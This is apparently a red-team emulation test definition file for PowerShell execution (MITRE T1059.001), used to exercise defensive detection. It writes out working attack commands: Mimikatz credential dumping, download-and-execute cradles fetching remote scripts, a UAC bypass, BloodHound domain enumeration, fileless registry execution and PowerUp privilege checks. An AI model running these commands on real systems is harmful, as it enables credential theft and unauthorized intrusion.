@@ -1,0 +1,434 @@
+technique_id: T1059.001
+name: 'Command and Scripting Interpreter: PowerShell'
+platform: windows
+tests:
+- name: Mimikatz
+  description: Download Mimikatz and dump credentials. Upon execution, mimikatz dump
+    details and password hashes will be displayed.
+  command: 'Import-Module "#{mimpath}"
+
+    Invoke-Mimikatz -DumpCreds
+
+    '
+  cleanup: 'Remove-Item "#{mimpath}" -Force -ErrorAction SilentlyContinue
+
+    '
+  input_arguments:
+    mimurl:
+      description: Mimikatz url
+      type: url
+      default: https://raw.githubusercontent.com/PowerShellMafia/PowerSploit/f650520c4b1004daf8b3ec08007a0b945b91253a/Exfiltration/Invoke-Mimikatz.ps1
+    mimpath:
+      description: Local path to save Invoke-Mimikatz.ps1
+      type: path
+      default: PathToAtomicsFolder\..\ExternalPayloads\Powersploit\Invoke-Mimikatz.ps1
+- name: Run BloodHound from local disk
+  description: 'Upon execution SharpHound will be downloaded to disk, imported and
+    executed. It will set up collection methods, run and then compress and store the
+    data to the temp directory on the machine. If system is unable to contact a domain,
+    proper execution will not occur.
+
+
+    Successful execution will produce stdout message stating "SharpHound Enumeration
+    Completed". Upon completion, final output will be a *BloodHound.zip file.'
+  command: 'import-module "PathToAtomicsFolder\..\ExternalPayloads\SharpHound.ps1"
+
+    try { Invoke-BloodHound -OutputDirectory $env:Temp }
+
+    catch { $_; exit $_.Exception.HResult}
+
+    Start-Sleep 5
+
+    '
+  cleanup: 'Remove-Item $env:Temp\*BloodHound.zip -Force
+
+    '
+  input_arguments: {}
+- name: Run Bloodhound from Memory using Download Cradle
+  description: 'Upon execution SharpHound will load into memory and execute against
+    a domain. It will set up collection methods, run and then compress and store the
+    data to the temp directory. If system is unable to contact a domain, proper execution
+    will not occur.
+
+
+    Successful execution will produce stdout message stating "SharpHound Enumeration
+    Completed". Upon completion, final output will be a *BloodHound.zip file.'
+  command: 'write-host "Remote download of SharpHound.ps1 into memory, followed by
+    execution of the script" -ForegroundColor Cyan
+
+    IEX (New-Object Net.Webclient).DownloadString(''https://raw.githubusercontent.com/BloodHoundAD/BloodHound/804503962b6dc554ad7d324cfa7f2b4a566a14e2/Ingestors/SharpHound.ps1'');
+
+    Invoke-BloodHound -OutputDirectory $env:Temp
+
+    Start-Sleep 5
+
+    '
+  cleanup: 'Remove-Item $env:Temp\*BloodHound.zip -Force
+
+    '
+  input_arguments: {}
+- name: Mimikatz - Cradlecraft PsSendKeys
+  description: Run mimikatz via PsSendKeys. Upon execution, automated actions will
+    take place to open file explorer, open notepad and input code, then mimikatz dump
+    info will be displayed.
+  command: '$url=''https://raw.githubusercontent.com/PowerShellMafia/PowerSploit/f650520c4b1004daf8b3ec08007a0b945b91253a/Exfiltration/Invoke-Mimikatz.ps1'';$wshell=New-Object
+    -ComObject WScript.Shell;$reg=''HKCU:\Software\Microsoft\Notepad'';$app=''Notepad'';$props=(Get-ItemProperty
+    $reg);[Void][System.Reflection.Assembly]::LoadWithPartialName(''System.Windows.Forms'');@(@(''iWindowPosY'',([String]([System.Windows.Forms.Screen]::AllScreens)).Split(''}'')[0].Split(''='')[5]),@(''StatusBar'',0))|ForEach{SP
+    $reg (Item Variable:_).Value[0] (Variable _).Value[1]};$curpid=$wshell.Exec($app).ProcessID;While(!($title=GPS|?{(Item
+    Variable:_).Value.id-ieq$curpid}|ForEach{(Variable _).Value.MainWindowTitle})){Start-Sleep
+    -Milliseconds 500};While(!$wshell.AppActivate($title)){Start-Sleep -Milliseconds
+    500};$wshell.SendKeys(''^o'');Start-Sleep -Milliseconds 500;@($url,('' ''*1000),''~'')|ForEach{$wshell.SendKeys((Variable
+    _).Value)};$res=$Null;While($res.Length -lt 2){[Windows.Forms.Clipboard]::Clear();@(''^a'',''^c'')|ForEach{$wshell.SendKeys((Item
+    Variable:_).Value)};Start-Sleep -Milliseconds 500;$res=([Windows.Forms.Clipboard]::GetText())};[Windows.Forms.Clipboard]::Clear();@(''%f'',''x'')|ForEach{$wshell.SendKeys((Variable
+    _).Value)};If(GPS|?{(Item Variable:_).Value.id-ieq$curpid}){@(''{TAB}'',''~'')|ForEach{$wshell.SendKeys((Item
+    Variable:_).Value)}};@(''iWindowPosDY'',''iWindowPosDX'',''iWindowPosY'',''iWindowPosX'',''StatusBar'')|ForEach{SP
+    $reg (Item Variable:_).Value $props.((Variable _).Value)};IEX($res);invoke-mimikatz
+    -dumpcr
+
+    '
+  cleanup: ''
+  input_arguments: {}
+- name: Invoke-AppPathBypass
+  description: 'Note: Windows 10 only. Upon execution windows backup and restore window
+    will be opened.
+
+
+    Bypass is based on: https://enigma0x3.net/2017/03/14/bypassing-uac-using-app-paths/'
+  command: 'Powershell.exe "IEX (New-Object Net.WebClient).DownloadString(''https://raw.githubusercontent.com/enigma0x3/Misc-PowerShell-Stuff/a0dfca7056ef20295b156b8207480dc2465f94c3/Invoke-AppPathBypass.ps1'');
+    Invoke-AppPathBypass -Payload ''C:\Windows\System32\cmd.exe''"
+
+    '
+  cleanup: ''
+  input_arguments: {}
+- name: Powershell MsXml COM object - with prompt
+  description: 'Powershell MsXml COM object. Not proxy aware, removing cache although
+    does not appear to write to those locations. Upon execution, "Download Cradle
+    test success!" will be displayed.
+
+
+    Provided by https://github.com/mgreen27/mgreen27.github.io'
+  command: 'powershell.exe -exec bypass -noprofile "$comMsXml=New-Object -ComObject
+    MsXml2.ServerXmlHttp;$comMsXml.Open(''GET'',''#{url}'',$False);$comMsXml.Send();IEX
+    $comMsXml.ResponseText"
+
+    '
+  cleanup: ''
+  input_arguments:
+    url:
+      description: url of payload to execute
+      type: url
+      default: https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1059.001/src/test.ps1
+- name: Powershell XML requests
+  description: 'Powershell xml download request. Upon execution, "Download Cradle
+    test success!" will be dispalyed.
+
+
+    Provided by https://github.com/mgreen27/mgreen27.github.io'
+  command: '"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe" -exec bypass
+    -noprofile "$Xml = (New-Object System.Xml.XmlDocument);$Xml.Load(''#{url}'');$Xml.command.a.execute
+    | IEX"
+
+    '
+  cleanup: ''
+  input_arguments:
+    url:
+      description: url of payload to execute
+      type: url
+      default: https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1059.001/src/test.xml
+- name: Powershell invoke mshta.exe download
+  description: 'Powershell invoke mshta to download payload. Upon execution, a new
+    PowerShell window will be opened which will display "Download Cradle test success!".
+
+
+    Provided by https://github.com/mgreen27/mgreen27.github.io'
+  command: 'C:\Windows\system32\cmd.exe /c "mshta.exe javascript:a=GetObject(''script:#{url}'').Exec();close()"
+
+    '
+  cleanup: ''
+  input_arguments:
+    url:
+      description: url of payload to execute
+      type: url
+      default: https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1059.001/src/mshta.sct
+- name: Powershell Invoke-DownloadCradle
+  description: 'Provided by https://github.com/mgreen27/mgreen27.github.io
+
+    Invoke-DownloadCradle is used to generate Network and Endpoint artifacts.'
+  command: ''
+  cleanup: ''
+  input_arguments: {}
+- name: PowerShell Fileless Script Execution
+  description: 'Execution of a PowerShell payload from the Windows Registry similar
+    to that seen in fileless malware infections. Upon exection, open "C:\Windows\Temp"
+    and verify that
+
+    ttpnt-marker.txt is in the folder.'
+  command: '# Encoded payload in next command is the following "Set-Content -path
+    "$env:SystemRoot/Temp/art-marker.txt" -value "Hello from the Atomic Red Team""
+
+    reg.exe add "HKEY_CURRENT_USER\Software\Classes\AtomicRedTeam" /v ART /t REG_SZ
+    /d "U2V0LUNvbnRlbnQgLXBhdGggIiRlbnY6U3lzdGVtUm9vdC9UZW1wL2FydC1tYXJrZXIudHh0IiAtdmFsdWUgIkhlbGxvIGZyb20gdGhlIEF0b21pYyBSZWQgVGVhbSI="
+    /f
+
+    iex ([Text.Encoding]::ASCII.GetString([Convert]::FromBase64String((gp ''HKCU:\Software\Classes\AtomicRedTeam'').ART)))
+
+    '
+  cleanup: 'Remove-Item -path C:\Windows\Temp\art-marker.txt -Force -ErrorAction Ignore
+
+    Remove-Item HKCU:\Software\Classes\AtomicRedTeam -Force -ErrorAction Ignore
+
+    '
+  input_arguments: {}
+- name: NTFS Alternate Data Stream Access
+  description: Creates a file with an alternate data stream and simulates executing
+    that hidden code/file. Upon execution, "Stream Data Executed" will be displayed.
+  command: 'Add-Content -Path #{ads_file} -Value ''Write-Host "Stream Data Executed"''
+    -Stream ''streamCommand''
+
+    $streamcommand = Get-Content -Path #{ads_file} -Stream ''streamcommand''
+
+    Invoke-Expression $streamcommand
+
+    '
+  cleanup: 'Remove-Item #{ads_file} -Force -ErrorAction Ignore
+
+    '
+  input_arguments:
+    ads_file:
+      description: File created to store Alternate Stream Data
+      type: string
+      default: $env:TEMP\NTFS_ADS.txt
+- name: PowerShell Session Creation and Use
+  description: 'Connect to a remote powershell session and interact with the host.
+
+    Upon execution, network test info and ''T1086 PowerShell Session Creation and
+    Use'' will be displayed.'
+  command: 'New-PSSession -ComputerName #{hostname_to_connect}
+
+    Test-Connection $env:COMPUTERNAME
+
+    Set-Content -Path $env:TEMP\T1086_PowerShell_Session_Creation_and_Use -Value "T1086
+    PowerShell Session Creation and Use"
+
+    Get-Content -Path $env:TEMP\T1086_PowerShell_Session_Creation_and_Use
+
+    Remove-Item -Force $env:TEMP\T1086_PowerShell_Session_Creation_and_Use
+
+    '
+  cleanup: ''
+  input_arguments:
+    hostname_to_connect:
+      description: The host to connect to, by default it will connect to the local
+        machine
+      type: string
+      default: $env:COMPUTERNAME
+- name: ATHPowerShellCommandLineParameter -Command parameter variations
+  description: Executes powershell.exe with variations of the -Command parameter
+  command: 'Out-ATHPowerShellCommandLineParameter -CommandLineSwitchType #{command_line_switch_type}
+    -CommandParamVariation #{command_param_variation} -Execute -ErrorAction Stop'
+  cleanup: ''
+  input_arguments:
+    command_line_switch_type:
+      description: The type of supported command-line switch to use
+      type: string
+      default: Hyphen
+    command_param_variation:
+      description: The "Command" parameter variation to use
+      type: string
+      default: C
+- name: ATHPowerShellCommandLineParameter -Command parameter variations with encoded
+    arguments
+  description: Executes powershell.exe with variations of the -Command parameter with
+    encoded arguments supplied
+  command: 'Out-ATHPowerShellCommandLineParameter -CommandLineSwitchType #{command_line_switch_type}
+    -CommandParamVariation #{command_param_variation} -UseEncodedArguments -EncodedArgumentsParamVariation
+    #{encoded_arguments_param_variation} -Execute -ErrorAction Stop'
+  cleanup: ''
+  input_arguments:
+    command_line_switch_type:
+      description: The type of supported command-line switch to use
+      type: string
+      default: Hyphen
+    command_param_variation:
+      description: The "Command" parameter variation to use
+      type: string
+      default: C
+    encoded_arguments_param_variation:
+      description: The "EncodedArguments" parameter variation to use
+      type: string
+      default: EA
+- name: ATHPowerShellCommandLineParameter -EncodedCommand parameter variations
+  description: Executes powershell.exe with variations of the -EncodedCommand parameter
+  command: 'Out-ATHPowerShellCommandLineParameter -CommandLineSwitchType #{command_line_switch_type}
+    -EncodedCommandParamVariation #{encoded_command_param_variation} -Execute -ErrorAction
+    Stop'
+  cleanup: ''
+  input_arguments:
+    command_line_switch_type:
+      description: The type of supported command-line switch to use
+      type: string
+      default: Hyphen
+    encoded_command_param_variation:
+      description: The "EncodedCommand" parameter variation to use
+      type: string
+      default: E
+- name: ATHPowerShellCommandLineParameter -EncodedCommand parameter variations with
+    encoded arguments
+  description: Executes powershell.exe with variations of the -EncodedCommand parameter
+    with encoded arguments supplied
+  command: 'Out-ATHPowerShellCommandLineParameter -CommandLineSwitchType #{command_line_switch_type}
+    -EncodedCommandParamVariation #{encoded_command_param_variation} -UseEncodedArguments
+    -EncodedArgumentsParamVariation #{encoded_arguments_param_variation} -Execute
+    -ErrorAction Stop'
+  cleanup: ''
+  input_arguments:
+    encoded_command_param_variation:
+      description: The "EncodedCommand" parameter variation to use
+      type: string
+      default: E
+    command_line_switch_type:
+      description: The type of supported command-line switch to use
+      type: string
+      default: Hyphen
+    encoded_arguments_param_variation:
+      description: The "EncodedArguments" parameter variation to use
+      type: string
+      default: EncodedArguments
+- name: PowerShell Command Execution
+  description: Use of obfuscated PowerShell to execute an arbitrary command; outputs
+    "Hello, from PowerShell!". Example is from the 2021 Threat Detection Report by
+    Red Canary.
+  command: 'powershell.exe -e  #{obfuscated_code}
+
+    '
+  cleanup: ''
+  input_arguments:
+    obfuscated_code:
+      description: 'Defaults to: Invoke-Expression with a "Write-Host" line.'
+      type: string
+      default: JgAgACgAZwBjAG0AIAAoACcAaQBlAHsAMAB9ACcAIAAtAGYAIAAnAHgAJwApACkAIAAoACIAVwByACIAKwAiAGkAdAAiACsAIgBlAC0ASAAiACsAIgBvAHMAdAAgACcASAAiACsAIgBlAGwAIgArACIAbABvACwAIABmAHIAIgArACIAbwBtACAAUAAiACsAIgBvAHcAIgArACIAZQByAFMAIgArACIAaAAiACsAIgBlAGwAbAAhACcAIgApAA==
+- name: PowerShell Invoke Known Malicious Cmdlets
+  description: Powershell execution of known Malicious PowerShell Cmdlets
+  command: "$malcmdlets = #{Malicious_cmdlets}\nforeach ($cmdlets in $malcmdlets)\
+    \ {\n    \"function $cmdlets { Write-Host Pretending to invoke $cmdlets }\"}\n\
+    foreach ($cmdlets in $malcmdlets) {\n    $cmdlets}\n"
+  cleanup: ''
+  input_arguments:
+    Malicious_cmdlets:
+      description: Known Malicious Cmdlets
+      type: string
+      default: '"Add-Persistence", "Find-AVSignature", "Get-GPPAutologon", "Get-GPPPassword",
+        "Get-HttpStatus", "Get-Keystrokes", "Get-SecurityPackages", "Get-TimedScreenshot",
+        "Get-VaultCredential", "Get-VolumeShadowCopy", "Install-SSP", "Invoke-CredentialInjection",
+        "Invoke-DllInjection", "Invoke-Mimikatz", "Invoke-NinjaCopy", "Invoke-Portscan",
+        "Invoke-ReflectivePEInjection", "Invoke-ReverseDnsLookup", "Invoke-Shellcode",
+        "Invoke-TokenManipulation", "Invoke-WmiCommand", "Mount-VolumeShadowCopy",
+        "New-ElevatedPersistenceOption", "New-UserPersistenceOption", "New-VolumeShadowCopy",
+        "Out-CompressedDll", "Out-EncodedCommand", "Out-EncryptedScript", "Out-Minidump",
+        "PowerUp", "PowerView", "Remove-Comments", "Remove-VolumeShadowCopy", "Set-CriticalProcess",
+        "Set-MasterBootRecord"
+
+        '
+- name: PowerUp Invoke-AllChecks
+  description: Check for privilege escalation paths using PowerUp from PowerShellMafia
+  command: '[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12
+
+    iex(iwr https://raw.githubusercontent.com/PowerShellMafia/PowerSploit/d943001a7defb5e0d1657085a77a0e78609be58f/Privesc/PowerUp.ps1
+    -UseBasicParsing)
+
+    Invoke-AllChecks
+
+    '
+  cleanup: ''
+  input_arguments: {}
+- name: Abuse Nslookup with DNS Records
+  description: 'Red teamer''s avoid IEX and Invoke-WebRequest in your PowerShell commands.
+    Instead, host a text record with a payload to compromise hosts.
+
+    [reference](https://twitter.com/jstrosch/status/1237382986557001729)'
+  command: '# creating a custom nslookup function that will indeed call nslookup but
+    forces the result to be "whoami"
+
+    # this would not be part of a real attack but helpful for this simulation
+
+    function nslookup  { &"$env:windir\system32\nslookup.exe" @args | Out-Null; @("","whoami")}
+
+    powershell .(nslookup -q=txt example.com 8.8.8.8)[-1]
+
+    '
+  cleanup: ''
+  input_arguments: {}
+- name: SOAPHound - Dump BloodHound Data
+  description: 'Dump BloodHound data using SOAPHound. Upon execution, BloodHound data
+    will be dumped and stored in the specified output directory.
+
+    src: https://github.com/FalconForceTeam/SOAPHound'
+  command: '#{soaphound_path} --user #{user} --password #{password} --domain #{domain}
+    --dc #{dc} --bhdump --cachefilename #{cachefilename} --outputdirectory #{outputdirectory}
+
+    '
+  cleanup: ''
+  input_arguments:
+    user:
+      description: Username for authentication
+      type: string
+      default: $env:USERNAME
+    password:
+      description: Password for authentication
+      type: string
+      default: P@ssword1
+    domain:
+      description: Domain for authentication
+      type: string
+      default: $env:USERDOMAIN
+    dc:
+      description: Domain Controller IP
+      type: string
+      default: 10.0.1.14
+    cachefilename:
+      description: Cache filename
+      type: string
+      default: c:\temp\cache.txt
+    outputdirectory:
+      description: Output directory
+      type: string
+      default: c:\temp\test2
+    soaphound_path:
+      description: Path to SOAPHound binary
+      type: string
+      default: PathToAtomicsFolder\T1059.001\bin\SOAPHound.exe
+- name: SOAPHound - Build Cache
+  description: 'Build cache using SOAPHound. Upon execution, a cache will be built
+    and stored in the specified cache filename.
+
+    src: https://github.com/FalconForceTeam/SOAPHound'
+  command: '#{soaphound_path} --user $(#{user})@$(#{domain}) --password #{password}
+    --dc #{dc} --buildcache --cachefilename #{cachefilename}
+
+    '
+  cleanup: ''
+  input_arguments:
+    user:
+      description: Username for authentication
+      type: string
+      default: $env:USERNAME
+    password:
+      description: Password for authentication
+      type: string
+      default: P@ssword1
+    domain:
+      description: Domain for authentication
+      type: string
+      default: $env:USERDOMAIN
+    dc:
+      description: Domain Controller IP
+      type: string
+      default: 10.0.1.14
+    cachefilename:
+      description: Cache filename
+      type: string
+      default: c:\temp\cache.txt
+    soaphound_path:
+      description: Path to SOAPHound binary
+      type: string
+      default: PathToAtomicsFolder\T1059.001\bin\SOAPHound.exe
